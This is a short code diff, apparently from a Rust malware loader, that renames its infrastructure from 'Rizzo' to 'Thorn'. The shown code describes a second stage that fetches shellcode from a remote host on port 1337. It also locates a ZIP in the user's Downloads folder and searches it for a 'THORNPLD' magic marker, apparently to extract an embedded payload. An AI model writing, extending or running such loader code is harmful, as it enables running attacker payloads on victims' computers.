@@ -23,8 +23,8 @@ fn main() {
         None => return,
     };
 
-    // Stage 2: Fetch shellcode from Rizzo at runtime.
-    // Format: https://<rizzo-host>:1337/api/shellcode/<id>
+    // Stage 2: Fetch shellcode from Thorn at runtime.
+    // Format: https://<thorn-host>:1337/api/shellcode/<id>
     // Find the ZIP in %USERPROFILE%\Downloads
     let downloads = match std::env::var("USERPROFILE") {
         Ok(p) => std::path::PathBuf::from(p).join("Downloads"),
@@ -46,7 +46,7 @@ fn main() {
         Err(_) => return,
     };
 
-    const MAGIC: &[u8] = b"RIZZOPLD";
+    const MAGIC: &[u8] = b"THORNPLD";
     let pos = match zip_bytes.windows(8).position(|w| w == MAGIC) {
         Some(p) => p,
         None => return,
